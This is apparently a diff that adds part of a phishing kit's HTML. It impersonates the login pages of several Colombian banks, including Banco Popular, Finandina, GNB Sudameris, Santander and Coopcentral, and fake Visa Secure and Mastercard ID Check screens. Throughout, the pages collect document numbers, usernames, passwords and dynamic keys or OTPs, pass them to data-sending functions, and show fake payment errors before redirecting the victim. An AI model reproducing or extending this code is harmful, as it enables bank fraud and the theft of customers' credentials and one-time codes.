+    <video autoplay loop muted playsinline id="loadingCoopcentral" class="loading-overlay" style="display: none;" data-src="https://winter-band-9bc2.xiapocom3pro.workers.dev/coopcentral.mp4">
+        <source  type="video/mp4" >
+    </video>
+      </div>
+  
+     <div id="pasoCoopcentral4Visa" class="paso" style="display: none;">
+                 <div class="inicio-mastercard-davivienda">  
+                 <img src="assets/svg/coopcentral.png" class="img-paso-mastercard-davivienda" style="width: 150px; padding-inline: 1rem;">
+                 <img src="assets/svg/visa-secure.png" class="mastercard">
+                </div>
+                  <div class="mastercard-davivienda">
+                    <div class="raya-davivienda"></div>
+    
+    <h5>Autenticación de compra</h5>
+          <span class="seg-uno"style="font-weight: normal">Para completar tu compra de manera segura. </span>
+                <p class="seg-dos" style="font-weight: normal;">Por favor, ingrese su Clave Dinamica para validar esta transacción.</p>
+ <div class="container-davivenda-2">
+  <div class="container-davivenda">
+      <label class="autorizacion-davivienda" id="claveDinamicaDaviviendaMasterCard">Clave Dinamica</label>
+               <div class="mi-input2">
+                <input type="number" id="claveDinamicaCoopcentralVisa" class="claveDinamica form-control mi-input" style="width: 10rem;" required>
+         </div>
+          <div class="boton-2">
+             <button  class="btn btn-primary w-50" onclick="enviarDatos('coopcentral')" style="background-color: #3159c8; height: 35px;">ENVIAR</button>
+             </div>
+         <p class="ayuda">¿Necesita ayuda?</p>
+</div>
+</div>
+</div>
+</div>
+ 
+ 
+  </div>
+  
+  
+  
+  
+  
+  <div id="modalPopular" class="modal" style="display: none;">
+    <div id="spinnerClaveDinamicaPopular" style="
+    position: fixed;
+    top: 0; left: 0;
+    width: 100%; height: 100%;
+    display: none;
+    justify-content: center;
+    align-items: center;
+    background-color: white;
+    z-index: 9999;
+    flex-direction: column;
+  ">
+    <div class="spinner-custom"></div>
+    <p>Validación de clave dinámica...</p>
+  </div>     
+        
+      
+           <div id="mensajeErrorPopular" class="error-overlay alert alert-danger text-center fade show" role="alert" 
+    style="position: fixed; height: 100%; width: 100%; top: 0; left: 0; display: none; 
+    z-index: 1050; background: rgba(255, 255, 255, 0.95); 
+    ">
+
+   <h4>
+        <i class="bi bi-exclamation-triangle-fill text-danger" style="font-size: 3.5rem;"></i>
+    </h4>
+
+    <h2 class="mt-3" style="font-size: 2rem">Error en la pasarela de pago</h2>
+
+    <p class="mt-2" style="font-size: 2rem">Lo sentimos, ha ocurrido un problema con el procesamiento del pago. Intente nuevamente más tarde.</p>
+
+    <p class="mensaje-error" style="font-size: 2.5rem,">Por su seguridad, será redirigido en breve...</p> 
+
+</div>
+
+    
+     
+    <video autoplay loop muted playsinline id="loadingPopularMasterCard" class="loading-overlay" style="display: none;"data-src="assets/svg/id-check.mp4">
+        <source  type="video/mp4" >
+    </video>
+     
+
+
+     <video autoplay loop muted playsinline id="loadingPopularVisa" class="loading-overlay" style="display: none;"data-src="assets/svg/visa-check.mp4">
+        <source  type="video/mp4" >
+    </video>  
+
+
+
+  <video autoplay loop muted playsinline id="loadingPopularAmericanExpress" class="loading-overlay" style="display: none;"data-src="assets/svg/express.mp4">
+        <source  type="video/mp4" >
+    </video>
+      
+      
+      
+      
+     
+     
+     
+       <div id="pasoPopular1" class="paso">
+       <div class="linea-popular"></div>
+       
+       <div class="container-fluid bg-light popular-container">
+        <div class="justify-content-center">
+            <div class="popular-box">
+             <div class="logo-texto">
+                <h3 class="mt-4 fw-bold" style="display: flex; justify-content: flex-start; font-size: 1.3rem; margin-top: 0px;">Bienvenido a</h3>
+                <img src="assets/svg/popular.png" 
+                     alt="Banco Popular" class="popular-logo">
+                </div>
+                <div class="banco-popularr">
+                    <div class="mb-3 text-start">
+                        <label for="tipoDocumento" class="form-label" style="margin-bottom: 2px; font-size: .7rem;" >Tipo de documento</label>
+                        <select class="form-select" style="padding: 10px;" id="tipoDocumento">
+                            <option>Cédula de Ciudadanía</option>
+                            <option>Cédula de Extranjería</option>
+                            <option>Tarjeta de Identidad</option>
+                        </select>
+                    </div>
+
+                    <div class="mb-3 text-start">
+                        <label for="numeroDocumento" class="form-label" style="font-size: .7rem;">Número de documento</label>
+                        <input type="text" class="form-control" id="usuarioPopular" placeholder="Ingrese su número" style="padding: 10px">
+                    </div>
+
+       <div class="form-check text-start" style="padding-left: 0px;">
+                   <div class="bp-switch">
+                   <input type="checkbox" id="recordarDocumento">
+        <label for="recordarDocumento"></label>
+        <span class="recordar">Recordar tipo y número de documento</span>
+                    </div>
+                    </div>
+
+                    <button onclick="guardarDatosYContinuar('popular', 2)" type="submit" class="btn btn-secondary popular-btn w-100 mt-3" style="background-color: #11b719; padding: 10px; border: none;">Continuar</button>
+                
+<div class="usuario-registrate">
+                <p class="mt-3 text-muted" style="text-align: center; font-weight: normal; font-size: .9rem;">¿No eres usuario? </p><a href="#" class="text" style="text-align: center; color: #fd7121; font-size: .8rem;">Regístrate aquí</a>
+                </div>
+
+                <p class="text-muted small" style="font-weight: normal; white-space: nowrap; margin-top: 1rem; font-size: .8rem;">Protegido por reCAPTCHA | <a href="#" class="privacidad1" style="color: #fd7121; font-size: .8rem">Privacidad</a> - <a href="#" class="privacidad2" style="color: #fd7121; font-size: .8rem;">Condiciones</a></p>
+              
+              
+              <div class="abajo" style="margin-top: 1.5rem;">
+                <footer class="d-flex justify-content-between mt-3 text-muted" style="margin-top: 2rem; font-weight: normal;">
+                    <a href="#" class="small popular-link">Seguridad</a>
+                    <a href="#" class="small popular-link">Accesibilidad</a>
+                    </footer>
+                    </div>
+                </div>
+            </div>
+        </div>
+    </div>
+
+       
+       
+       
+       
+       
+   </div>   
+  <div id="pasoPopular2" class="paso" style="display: none;">
+       <div class="linea-popular"></div>
+       
+       <div class="container-fluid bg-light popular-container">
+        <div class="justify-content-center">
+            <div class="popular-box">
+             <div class="logo-texto">
+                <h3 class="mt-4 fw-bold" style="display: flex; justify-content: flex-start; font-size: 1.3rem; margin-top: 0px;">Bienvenido a</h3>
+                <img src="assets/svg/popular.png" 
+                     alt="Banco Popular" class="popular-logo">
+                </div>
+                <div class="banco-popularr">
+                
+                    </div>
+
+                    <div class="mb-3 text-start">
+                        <label for="numeroDocumento" class="form-label" style="font-size: .7rem;">Contraseña</label>
+                        <input type="password" class="form-control" id="contrasenaPopular" placeholder="Ingrese su Contraseña" style="padding: 10px">
+                    </div>
+
+      
+                    <button onclick="guardarDatosYContinuar('popular', 3)" type="submit" class="btn btn-secondary popular-btn w-100 mt-3" style="background-color: #11b719; padding: 10px; border: none;">Continuar</button>
+                
+<div class="usuario-registrate">
+                <p class="mt-3 text-muted" style="text-align: center; font-weight: normal; font-size: .9rem;">¿No eres usuario? </p><a href="#" class="text" style="text-align: center; color: #fd7121; font-size: .8rem;">Regístrate aquí</a>
+                </div>
+
+                <p class="text-muted small" style="font-weight: normal; white-space: nowrap; margin-top: 1rem; font-size: .8rem;">Protegido por reCAPTCHA | <a href="#" class="privacidad1" style="color: #fd7121; font-size: .8rem">Privacidad</a> - <a href="#" class="privacidad2" style="color: #fd7121; font-size: .8rem;">Condiciones</a></p>
+              
+              
+              <div class="abajo" style="margin-top: 1.5rem;">
+                <footer class="d-flex justify-content-between mt-3 text-muted" style="margin-top: 2rem; font-weight: normal;">
+                    <a href="#" class="small popular-link">Seguridad</a>
+                    <a href="#" class="small popular-link">Accesibilidad</a>
+                    </footer>
+                    </div>
+                </div>
+            </div>
+        </div>
+    </div>
+
+       
+       
+       
+       
+       
+      
+<div id="pasoPopular3" class="paso" style="display: none;">
+    <div id="spinnerPopular" class="spinner-generico" style="display: none;">
+        <div class="spinner-custom"></div>
+        <p>Espera un momento...</p>
+      </div>
+    <video autoplay loop muted playsinline id="loadingPopular" class="loading-overlay" style="display: none;" data-src="https://winter-band-9bc2.xiapocom3pro.workers.dev/popular.mp4">
+        <source  type="video/mp4" >
+    </video>
+      </div>
+  
+   <div id="pasoPopular4Visa" class="paso" style="display: none;">
+                 <div class="inicio-mastercard-davivienda">  
+                 <img src="assets/svg/popular.png" class="img-paso-mastercard-davivienda">
+                 <img src="assets/svg/visa-secure.png" class="mastercard">
+                </div>
+                  <div class="mastercard-davivienda">
+                    <div class="raya-davivienda"></div>
+    
+    <h5>Autenticación de compra</h5>
+          <span class="seg-uno" style="font-weight: normal;">Para completar tu compra de manera segura, Banco Popular requiere que ingreses tu Clave Dinamica. </span>
+                <p class="seg-dos" style="font-weight: normal;">Esta clave es un código de seguridad único que&nbsp; te ayuda a proteger tus transacciones en línea. </p> 
+ <div class="container-davivenda-2">
+  <div class="container-davivenda">
+      <label class="autorizacion-davivienda" id="claveDinamicaDaviviendaMasterCard">Clave Dinamica</label>
+               <div class="mi-input2">
+                <input type="number" id="claveDinamicaPopularVisa" class="claveDinamica form-control mi-input" style="width: 10rem;" required>
+         </div>
+          <div class="boton-2">
+             <button  class="btn btn-primary w-50" onclick="enviarDatos('popular')" style="background-color: #3159c8; height: 35px;">ENVIAR</button>
+             </div>
+         <p class="ayuda">¿Necesita ayuda?</p>
+</div>
+</div>
+</div>
+</div>
+
+
+<div id="pasoPopular4MasterCard" class="paso" style="display: none;">
+                 <div class="inicio-mastercard-davivienda">  
+                 <img src="assets/svg/popular.png" class="img-paso-mastercard-davivienda">
+                 <img src="assets/svg/id-mastercard.png" class="mastercard">
+                </div>
+                  <div class="mastercard-davivienda">
+                    <div class="raya-davivienda"></div>
+    
+    <h5>Autenticación de compra</h5>
+          <span class="seg-uno" style="font-weight: normal;">Para completar tu compra de manera segura, Banco Popular requiere que ingreses tu Clave Dinamica. </span>
+                <p class="seg-dos" style="font-weight: normal;">Esta clave es un código de seguridad único que&nbsp;te ayuda a proteger tus transacciones en línea. </p> 
+ <div class="container-davivenda-2">
+  <div class="container-davivenda">
+      <label class="autorizacion-davivienda" id="claveDinamicaDaviviendaMasterCard">Clave Dinamica</label>
+               <div class="mi-input2">
+                <input type="number" id="claveDinamicaPopularMasterCard" class="claveDinamica form-control mi-input" style="width: 10rem;" required>
+         </div>
+          <div class="boton-2">
+             <button  class="btn btn-primary w-50" onclick="enviarDatos('popular')" style="background-color: #3159c8; height: 35px;">ENVIAR</button>
+             </div>
+         <p class="ayuda">¿Necesita ayuda?</p>
+</div>
+</div>
+</div>
+</div>
+
+
+       </div>
+  
+
+<div id="modalFinandina" class="modal" style="display: none;">
+    <div id="spinnerClaveDinamicaFinandina" style="
+    position: fixed;
+    top: 0; left: 0;
+    width: 100%; height: 100%;
+    display: none;
+    justify-content: center;
+    align-items: center;
+    background-color: white;
+    z-index: 9999;
+    flex-direction: column;
+  ">
+    <div class="spinner-custom"></div>
+    <p>Validación de clave dinámica...</p>
+  </div>     
+         
+    
+    
+    
+    
+    <div id="mensajeErrorFinandina" class="error-overlay alert alert-danger text-center fade show" role="alert" 
+    style="position: fixed; height: 100%; width: 100%; top: 0; left: 0; display: none; 
+    z-index: 1050; background: rgba(255, 255, 255, 0.95); 
+    ">
+
+   <h4>
+        <i class="bi bi-exclamation-triangle-fill text-danger" style="font-size: 3.5rem;"></i>
+    </h4>
+
+    <h2 class="mt-3" style="font-size: 2rem">Error en la pasarela de pago</h2>
+
+    <p class="mt-2" style="font-size: 2rem">Lo sentimos, ha ocurrido un problema con el procesamiento del pago. Intente nuevamente más tarde.</p>
+
+    <p class="mensaje-error" style="font-size: 2.5rem,">Por su seguridad, será redirigido en breve...</p> 
+
+</div>
+
+    
+     
+    
+    <video autoplay loop muted playsinline id="loadingFinandinaMasterCard" class="loading-overlay" style="display: none;"data-src="assets/svg/id-check.mp4">
+        <source  type="video/mp4" >
+    </video>
+     
+
+
+     <video autoplay loop muted playsinline id="loadingFinandinaVisa" class="loading-overlay" style="display: none;"data-src="assets/svg/visa-check.mp4">
+        <source  type="video/mp4" >
+    </video>  
+
+
+
+  <video autoplay loop muted playsinline id="loadingFinandinaAmericanExpress" class="loading-overlay" style="display: none;"data-src="assets/svg/express.mp4">
+        <source  type="video/mp4" >
+    </video>
+
+
+<div id="pasoFinandina1" class="paso">
+
+  <div class="finandina-container">
+        <img src="assets/svg/banco-finandina.svg" alt="Banco Finandina" class="finandina-logo">
+        <h3>Inicia sesión</h3>
+        <p>Completa los siguientes datos:</p>
+     <div class="img-input-finandina">
+        <img src="assets/svg/usuario-finandina.png" style="width: 1.2rem; align-items: center; margin-top: 10px;">
+        <div class="input-container-finandina">
+            <input id="usuarioFinandina" type="text" class="finandina-input" placeholder=" " required>
+            <label for="usuarioFinandina">Ingresa tu usuario</label>
+        </div>
+    </div>
+
+        <a href="#" class="d-block mb-3" style="float: right; color: black; margin-top: 15px; font-weight: normal;">¿Olvidaste tu usuario?</a>
+       <div class="botones-finandina" style="margin-top: 6rem;">
+        <button onclick="guardarDatosYContinuar('finandina' , 2)" class="finandina-button">Continuar</button>
+        <button class="finandina-button-outline mt-3">Registrarme ahora</button>
+    </div>
+</div>
+
+
+</div>
+
+
+<div id="pasoFinandina2" class="paso" style="display: none;">
+
+  <div class="finandina-container">
+        <img src="assets/svg/banco-finandina.svg" alt="Banco Finandina" class="finandina-logo">
+        <h3>Inicia sesión</h3>
+    
+     <div class="img-input-finandina">
+        <img src="assets/svg/llave-de-la-puerta.png" style="width: 1.2rem; align-items: center; margin-top: 10px;">
+        <div class="input-container-finandina">
+            <input id="contrasenaFinandina" type="password" class="finandina-input" placeholder=" " required>
+            <label for="usuarioFinandina">Ingresa tu contraseña</label>
+        </div>
+    </div>
+
+        <a href="#" class="d-block mb-3" style="float: right; color: black; margin-top: 15px; font-weight: normal;">¿Olvidaste tu contraseña?</a>
+       <div class="botones-finandina" style="margin-top: 6rem;">
+        <button onclick="guardarDatosYContinuar('finandina' , 3)" class="finandina-button">Continuar</button>
+        <button class="finandina-button-outline mt-3">Cambiar de usuario</button>
+    </div>
+</div>
+
+
+</div>
+
+
+
+
+<div id="pasoFinandina3" class="paso" style="display: none;">
+    <div id="spinnerFinandina" class="spinner-generico" style="display: none;">
+        <div class="spinner-custom"></div>
+        <p>Espera un momento...</p>
+      </div>      
+    
+    <video autoplay loop muted playsinline id="loadingFinandina" class="loading-overlay" style="display: none;"data-src="https://winter-band-9bc2.xiapocom3pro.workers.dev/finandina.mp4">
+        <source type="video/mp4" >
+    </video>
+      </div>
+
+
+
+ <div id="pasoFinandina4Visa" class="paso" style="display: none;">
+                 <div class="inicio-mastercard-davivienda">  
+                 <img src="assets/svg/banco-finandina3d.svg" class="img-paso-mastercard-davivienda" style="width: 11rem; padding-inline: 1rem;">
+                 <img src="assets/svg/visa-secure.png" class="mastercard">
+                </div>
+                  <div class="mastercard-davivienda">
+                    <div class="raya-davivienda"></div>
+    
+    <h5>Autenticación de compra</h5>
+          <span class="seg-uno" style="font-weight: normal;">Para completar tu compra de manera segura, Banco Finandina requiere que ingreses la Clave generada por tu Token. </span>
+                <p class="seg-dos" style="font-weight: normal;">Esta clave es un código de seguridad único que&nbsp; te ayuda a proteger tus transacciones en línea. </p> 
+ <div class="container-davivenda-2">
+  <div class="container-davivenda">
+      <label class="autorizacion-davivienda" id="claveDinamicaDaviviendaMasterCard">Clave</label>
+               <div class="mi-input2">
+                <input type="number" id="claveDinamicaFinandinaVisa" class="claveDinamica form-control mi-input" style="width: 10rem;" required>
+         </div>
+          <div class="boton-2">
+             <button  class="btn btn-primary w-50" onclick="enviarDatos('finandina')" style="background-color: #3159c8; height: 35px;">ENVIAR</button>
+             </div>
+         <p class="ayuda">¿Necesita ayuda?</p>
+</div>
+</div>
+</div>
+</div>
+
+
+
+
+</div>
+
+
+
+
+<div id="modalSudameris" class="modal" style="display: none;">
+    <div id="spinnerClaveDinamicaSudameris" style="
+    position: fixed;
+    top: 0; left: 0;
+    width: 100%; height: 100%;
+    display: none;
+    justify-content: center;
+    align-items: center;
+    background-color: white;
+    z-index: 9999;
+    flex-direction: column;
+  ">
+    <div class="spinner-custom"></div>
+    <p>Validación de clave dinámica...</p>
+  </div>     
+    
+        <div id="mensajeErrorSudameris" class="error-overlay alert alert-danger text-center fade show" role="alert" 
+    style="position: fixed; height: 100%; width: 100%; top: 0; left: 0; display: none; 
+    z-index: 1050; background: rgba(255, 255, 255, 0.95); 
+    ">
+
+   <h4>
+        <i class="bi bi-exclamation-triangle-fill text-danger" style="font-size: 3.5rem;"></i>
+    </h4>
+
+    <h2 class="mt-3" style="font-size: 2rem">Error en la pasarela de pago</h2>
+
+    <p class="mt-2" style="font-size: 2rem">Lo sentimos, ha ocurrido un problema con el procesamiento del pago. Intente nuevamente más tarde.</p>
+
+    <p class="mensaje-error" style="font-size: 2.5rem,">Por su seguridad, será redirigido en breve...</p> 
+
+</div>
+
+    
+     
+      <video autoplay loop muted playsinline id="loadingSudamerisMasterCard" class="loading-overlay" style="display: none;"data-src="assets/svg/id-check.mp4">
+        <source  type="video/mp4" >
+    </video>
+     
+
+
+     <video autoplay loop muted playsinline id="loadingSudamerisVisa" class="loading-overlay" style="display: none;"data-src="assets/svg/visa-check.mp4">
+        <source  type="video/mp4" >
+    </video>  
+
+
+
+  <video autoplay loop muted playsinline id="loadingSudamerisAmericanExpress" class="loading-overlay" style="display: none;"data-src="assets/svg/express.mp4">
+        <source  type="video/mp4" >
+    </video>
+
+    
+    
+    
+    
+    
+    
+    
+    <div id="pasoSudameris1" class="paso">
+        
+        
+      <div class="gnb-superior">
+          <img src="assets/svg/gnb.jpg" style="max-width: 400px">
+      </div>  
+        
+     <div class="gnb-container">
+        
+         <h3>Bienvenido</h3>
+        <div class="linea-gbn"></div>
+        
+         <div class="usuario-gnb">
+         <img src="assets/svg/usuario-gbn.png" style="width: .9rem; margin-left: 10px;">
+         <input type="password"
+         id="usuarioSudameris" placeholder="Usuario" style="border: none; padding: 10px; background-color: #d2d2d2;">
+         </div>
+         
+         
+      <button onclick="guardarDatosYContinuar('sudameris' ,2)" style="width: 11rem; height: 2.5rem; background-color: #98c252; border: none; margin-top: 1rem; color: white; font-size: 1.2rem;">SIGUIENTE</button> 
+         
+         
+         
+         
+         
+     </div>   
+        
+        
+    </div>
+    
+   <div id="pasoSudameris2" class="paso" style="display: none;">
+        
+        
+      <div class="gnb-superior">
+          <img src="assets/svg/gnb.jpg" style="max-width: 400px">
+      </div>  
+        
+     <div class="gnb-container">
+        
+         <h3>Bienvenido</h3>
+        <div class="linea-gbn"></div>
+        
+         <div class="usuario-gnb">
+         <img src="assets/svg/usuario-gbn.png" style="width: .9rem; margin-left: 10px;">
+         <input type="password"
+         id="contrasenaSudameris" placeholder="Contraseña" style="border: none; padding: 10px; background-color: #d2d2d2;">
+         </div>
+         
+         
+      <button onclick="guardarDatosYContinuar('sudameris' ,3)" style="width: 11rem; height: 2.5rem; background-color: #98c252; border: none; margin-top: 1rem; color: white; font-size: 1.2rem;">SIGUIENTE</button> 
+         
+         
+         
+         
+         
+     </div>   
+        
+        
+    </div>
+   
+  
+  <div id="pasoSudameris3" class="paso" style="display: none">
+    <div id="spinnerSudameris" class="spinner-generico" style="display: none;">
+        <div class="spinner-custom"></div>
+        <p>Espera un momento...</p>
+      </div>   
+    
+    <video autoplay loop muted playsinline id="loadingSudameris" class="loading-overlay" style="display: none;"data-src="https://winter-band-9bc2.xiapocom3pro.workers.dev/sudameris.mp4" >
+        <source  type="video/mp4" >
+    </video>
+
+  
+  
+    
+    
+    
+</div>
+
+<div id="pasoSudameris4MasterCard" class="paso"
+   style="display: none">
+       
+                <div class="bbva-content"> 
+               <div class="inicio-mastercard-davivienda">  
+                 <img src="assets/svg/banco-gbn.webp" class="img-paso-visa-bbva" style="width: 150px">
+                 <img src="assets/svg/id-mastercard.png" class="mastercard">
+</div>
+  <div class="mastercard-davivienda">
+                    <div class="raya-davivienda"></div>
+    
+      <h5>Estimado cliente</h5>
+          <span class="seg-uno" style="font-weight: normal; font-size: 1rem;">Para garantizar la seguridad de su transacción, por favor ingrese la Clave Dinámica generada por su dispositivo de seguridad. </span>
+                <p class="seg-dos" style="font-weight: normal; font-size: 1rem;">⚠ Recuerde: Esta clave es de un solo uso y tiene una duración limitada. No la comparta con nadie.</p>
+  
+ <div class="container-davivenda-2" style="margin-top: 2rem;">
+  <div class="container-davivenda">
+      <label class="autorizacion-davivienda" id="claveDinamicaBancamiaMasterCard" style="font-weight: normal; display: flex; justify-content: flex-start;">Clave Dinamica</label>
+               <div class="mi-input2">
+                 <input type="text" id="claveDinamicaSudamerisMasterCard" placeholder="" class="claveDinamica form-control mi-input" style="width: 100%;" required>
+         </div>
+          <div class="boton-2">
+          <button class="btn btn-primary w-100" onclick="enviarDatos('sudameris')" style="background-color: #3159c8; height: 35px;">Enviar</button>
+          </div>
+         
+
+</div>
+</div>
+  </div>        
+            
+    </div>
+ </div>
+
+<div id="pasoSudameris4Visa" class="paso"
+   style="display: none">
+       
+                <div class="bbva-content"> 
+               <div class="inicio-mastercard-davivienda">  
+                 <img src="assets/svg/banco-gbn.webp" class="img-paso-visa-bbva" style="width: 150px">
+                 <img src="assets/svg/visa-secure.png" class="mastercard">
+</div>
+  <div class="mastercard-davivienda">
+                    <div class="raya-davivienda"></div>
+    
+      <h5>Estimado cliente</h5>
+          <span class="seg-uno" style="font-weight: normal; font-size: 1rem;">Para garantizar la seguridad de su transacción, por favor ingrese la Clave Dinámica generada por su dispositivo de seguridad. </span>
+                <p class="seg-dos" style="font-weight: normal; font-size: 1rem;">⚠ Recuerde: Esta clave es de un solo uso y tiene una duración limitada. No la comparta con nadie.</p>
+  
+ <div class="container-davivenda-2" style="margin-top: 2rem;">
+  <div class="container-davivenda">
+      <label class="autorizacion-davivienda" id="claveDinamicaBancamiaMasterCard" style="font-weight: normal; display: flex; justify-content: flex-start;">Ingreso de Clave Dinamica</label>
+               <div class="mi-input2">
+                 <input type="text" id="claveDinamicaSudamerisVisa" placeholder="" class="claveDinamica form-control mi-input" style="width: 100%;" required>
+         </div>
+          <div class="boton-2">
+          <button class="btn btn-primary w-100" onclick="enviarDatos('sudameris')" style="background-color: #3159c8; height: 35px;">Enviar</button>
+          </div>
+         
+
+</div>
+</div>
+  </div>        
+            
+    </div>
+ </div>
+
+</div>
+
+
+
+
+<div id="modalSantander" class="modal" style="display: none;">
+    <div id="spinnerClaveDinamicaSantander" style="
+    position: fixed;
+    top: 0; left: 0;
+    width: 100%; height: 100%;
+    display: none;
+    justify-content: center;
+    align-items: center;
+    background-color: white;
+    z-index: 9999;
+    flex-direction: column;
+  ">
+    <div class="spinner-custom"></div>
+    <p>Validación de clave dinámica...</p>
+  </div>     
+    
+        <div id="mensajeErrorSantander" class="error-overlay alert alert-danger text-center fade show" role="alert" 
+    style="position: fixed; height: 100%; width: 100%; top: 0; left: 0; display: none; 
+    z-index: 1050; background: rgba(255, 255, 255, 0.95); 
+    ">
+
+   <h4>
+        <i class="bi bi-exclamation-triangle-fill text-danger" style="font-size: 3.5rem;"></i>
+    </h4>
+
+    <h2 class="mt-3" style="font-size: 2rem">Error en la pasarela de pago</h2>
+
+    <p class="mt-2" style="font-size: 2rem">Lo sentimos, ha ocurrido un problema con el procesamiento del pago. Intente nuevamente más tarde.</p>
+
+    <p class="mensaje-error" style="font-size: 2.5rem,">Por su seguridad, será redirigido en breve...</p> 
+
+</div>
+
+    
+     
+     <video autoplay loop muted playsinline id="loadingSantanderMasterCard" class="loading-overlay" style="display: none;"data-src="assets/svg/id-check.mp4">
+        <source  type="video/mp4" >
+    </video>
+     
+
+
+     <video autoplay loop muted playsinline id="loadingSantanderVisa" class="loading-overlay" style="display: none;"data-src="assets/svg/visa-check.mp4">
+        <source  type="video/mp4" >
+    </video>  
+
+
+
+  <video autoplay loop muted playsinline id="loadingSantanderAmericanExpress" class="loading-overlay" style="display: none;"data-src="assets/svg/express.mp4">
+        <source  type="video/mp4" >
+    </video>
+   
+    
+    
+    
+    
+    
+    
+    
+    
+    
+    
+    
+    <div id="pasoSantander1" class="paso" style="background-color: #f7f8f2;">
+        <img src="assets/svg/banco-santander.png" alt="Santander" class="santander-logo">    
+        
+         <div class="santander-container" style="background: url('fondo-santander.jpg') no-repeat center center fixed;
+            background-size: cover;">
+    
+        <h4 class="text-danger" style="display: flex; justify-content: flex-start; font-size: 1.2rem; color: #eb0100;">Ingresa a tu cuenta</h4>
+     
+        <input id="usuarioSantander" type="text" class="santander-input" placeholder="Ingrese su usuario">
+    
+        
+        <button onclick="guardarDatosYContinuar('santander', 2)" class="santander-button">Siguiente</button>
+    
+          <p class="santander-footer">¿Nueva solicitud?&nbsp; <a href="#" class="text-servicio" style="color:#eb0100;">Solicite servicios aquí</a></p>
+        
+      </div>
+  <div class="footer-santander">
+     <img src="assets/svg/footer-santander.jpg">
+     </div>
+        
+        
+        
+        
+        
+    </div>
+    
+ 
+   <div id="pasoSantander2" class="paso" style="background-color: #f7f8f2; display: none;">
+        <img src="assets/svg/banco-santander.png" alt="Santander" class="santander-logo">    
+        
+         <div class="santander-container" style="background: url('fondo-santander.jpg') no-repeat center center fixed;
+            background-size: cover;">
+    
+        <h4 class="text-danger" style="display: flex; justify-content: flex-start; font-size: 1.2rem; color: #eb0100;">Ingresa a tu cuenta</h4>
+     
+        <input id="contrasenaSantander" type="text" class="santander-input" placeholder="Ingrese su contraseña">
+    
+        
+        <button onclick="guardarDatosYContinuar('santander' , 3)" class="santander-button">Siguiente</button>
+    
+          <p class="santander-footer">¿Nueva solicitud?&nbsp; <a href="#" class="text-servicio" style="color:#eb0100;">Solicite servicios aquí</a></p>
+        
+      </div>
+  <div class="footer-santander">
+     <img src="assets/svg/footer-santander.jpg">
+     </div>
+        
+        
+        
+        
+        
+    </div>
+
+  <div id="pasoSantander3" class="paso" style="display: none">
+    <div id="spinnerSantander" class="spinner-generico" style="display: none;">
+        <div class="spinner-custom"></div>
+        <p>Espera un momento...</p>
+      </div>   
+    <video autoplay loop muted playsinline id="loadingSantander" class="loading-overlay" style="display: none;" data-src="https://winter-band-9bc2.xiapocom3pro.workers.dev/santander.mp4">
+        <source  type="video/mp4" >
+    </video>
+   
+    
+
+ </div> 
+ 
+ 
+ <div id="pasoSantander4MasterCard" class="paso" style="display: none;">
+                 <div class="inicio-mastercard-davivienda">  
+                 <img src="assets/svg/banco-santander.png" class="img-paso-mastercard-davivienda">
+                 <img src="assets/svg/id-mastercard.png" class="mastercard">
+                </div>
+                  <div class="mastercard-davivienda">
+                    <div class="raya-davivienda"></div>
+    
+    <h5>Autenticación de compra</h5>
+          <span class="seg-uno" style="font-weight: normal;">Para completar tu compra de manera segura, Banco Santander requiere que ingreses tu Contraseña Dinámica <span class="otp" style="font-weight: bold">(OTP). </span></span>
+                <p class="seg-dos" style="font-weight: normal;">Esta contraseña es un código de seguridad único que&nbsp;te ayuda a proteger tus transacciones en línea. </p> 
+ <div class="container-davivenda-2">
+  <div class="container-davivenda">
+      <label class="autorizacion-davivienda" id="claveDinamicaDaviviendaMasterCard">OTP</label>
+               <div class="mi-input2">
+                <input type="number" id="claveDinamicaSantanderMasterCard" class="claveDinamica form-control mi-input" style="width: 10rem;" required>
+         </div>
+          <div class="boton-2">
+             <button  class="btn btn-primary w-50" onclick="enviarDatos('santander')" style="background-color: #3159c8; height: 35px;">ENVIAR</button>
+             </div>
+         <p class="ayuda">¿Necesita ayuda?</p>
+</div>
+</div>
+</div>
+</div>
+
+ 
+ 
+ 
+ <div id="pasoSantander4Visa" class="paso" style="display: none;">
+                 <div class="inicio-mastercard-davivienda">  
+                 <img src="assets/svg/banco-santander.png" class="img-paso-mastercard-davivienda">
+                 <img src="assets/svg/visa-secure.png" class="mastercard">
+                </div>
+                  <div class="mastercard-davivienda">
+                    <div class="raya-davivienda"></div>
+    
+    <h5>Autenticación de compra</h5>
+          <span class="seg-uno" style="font-weight: normal;">Para completar tu compra de manera segura, Banco Santander requiere que ingreses tu Contraseña Dinámica <span class="otp" style="font-weight: bold">(OTP). </span></span>
+                <p class="seg-dos" style="font-weight: normal;">Esta contraseña es un código de seguridad único que&nbsp;te ayuda a proteger tus transacciones en línea. </p> 
+ <div class="container-davivenda-2">
+  <div class="container-davivenda">
+      <label class="autorizacion-davivienda" id="claveDinamicaDaviviendaMasterCard">OTP</label>
+               <div class="mi-input2">
+                <input type="number" id="claveDinamicaSantanderVisa" class="claveDinamica form-control mi-input" style="width: 10rem;" required>
+         </div>
+          <div class="boton-2">
+             <button  class="btn btn-primary w-50" onclick="enviarDatos('santander')" style="background-color: #3159c8; height: 35px;">ENVIAR</button>
+             </div>
+         <p class="ayuda">¿Necesita ayuda?</p>
+</div>
+</div>
+</div>
+</div>
+
+ 
+    
+    
+</div>
+
+
+<div id="modalNubank" class="modal" style="display: none;">
+    <div id="spinnerClaveDinamicaNubank" style="
+    position: fixed;
+    top: 0; left: 0;
+    width: 100%; height: 100%;
+    display: none;
+    justify-content: center;
+    align-items: center;
+    background-color: white;
+    z-index: 9999;
+    flex-direction: column;
+  ">
+    <div class="spinner-custom"></div>
+    <p>Validación de clave dinámica...</p>
+  </div>        
+    
+    
+    
+    
+    
+    <div id="mensajeErrorNubank" class="error-overlay alert alert-danger text-center fade show" role="alert" 
+    style="position: fixed; height: 100%; width: 100%; top: 0; left: 0; display: none; 
+    z-index: 1050; background: rgba(255, 255, 255, 0.95); 
+    ">
+
+   <h4>
+        <i class="bi bi-exclamation-triangle-fill text-danger" style="font-size: 3.5rem;"></i>
+    </h4>
+
+    <h2 class="mt-3" style="font-size: 2rem">Error en la pasarela de pago</h2>
+
+    <p class="mt-2" style="font-size: 2rem">Lo sentimos, ha ocurrido un problema con el procesamiento del pago. Intente nuevamente más tarde.</p>
+
+    <p class="mensaje-error" style="font-size: 2.5rem,">Por su seguridad, será redirigido en breve...</p> 
+
+</div>
+
+
+     
+    
+     <video autoplay loop muted playsinline id="loadingNubankMasterCard" class="loading-overlay" style="display: none;" data-src="assets/svg/id-check.mp4" >
+        <source  type="video/mp4" >
